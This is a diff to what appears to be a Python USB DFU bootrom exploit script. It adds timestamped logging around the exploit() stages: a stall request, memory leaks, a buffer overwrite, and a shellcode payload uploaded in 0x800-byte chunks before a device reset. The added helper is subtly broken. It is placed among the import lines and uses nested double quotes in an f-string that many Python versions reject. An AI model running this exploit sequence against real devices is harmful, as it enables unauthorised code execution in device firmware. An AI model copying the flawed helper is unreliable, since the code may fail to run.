@@ -1,4 +1,7 @@
 import os
+
+def log_ts(msg):
+    print(f"[{time.strftime("%H:%M:%S")}] {msg}")
 import array, ctypes, os, struct, sys, time
 import usb
 import dfu
@@ -495,15 +498,19 @@ def exploit():
   time.sleep(0.5)
 
   device = dfu.acquire_device()
+  log_ts('Stage 4/6: Sending stall, 1 leak, overwrite, and shellcode payload...')
   usb_req_stall(device)
   if config.large_leak is not None:
     usb_req_leak(device)
   else:
     for i in range(config.leak):
       usb_req_leak(device)
-  libusb1_no_error_ctrl_transfer(device, 0, 0, 0, 0, config.overwrite, 100)
+  ret_ow = libusb1_no_error_ctrl_transfer(device, 0, 0, 0, 0, config.overwrite, 100)
+  log_ts('Overwrite transfer (%d bytes) result: %s' % (len(config.overwrite), str(ret_ow)))
   for i in range(0, len(payload), 0x800):
-    libusb1_no_error_ctrl_transfer(device, 0x21, 1, 0, 0, payload[i:i+0x800], 100)
+    ret_pl = libusb1_no_error_ctrl_transfer(device, 0x21, 1, 0, 0, payload[i:i+0x800], 100)
+    log_ts('Payload upload chunk (%d bytes) result: %s' % (min(0x800, len(payload)-i), str(ret_pl)))
+  log_ts('Stage 5/6: Final USB reset and reopening DFU handle...')
   dfu.usb_reset(device)
   dfu.release_device(device)
 
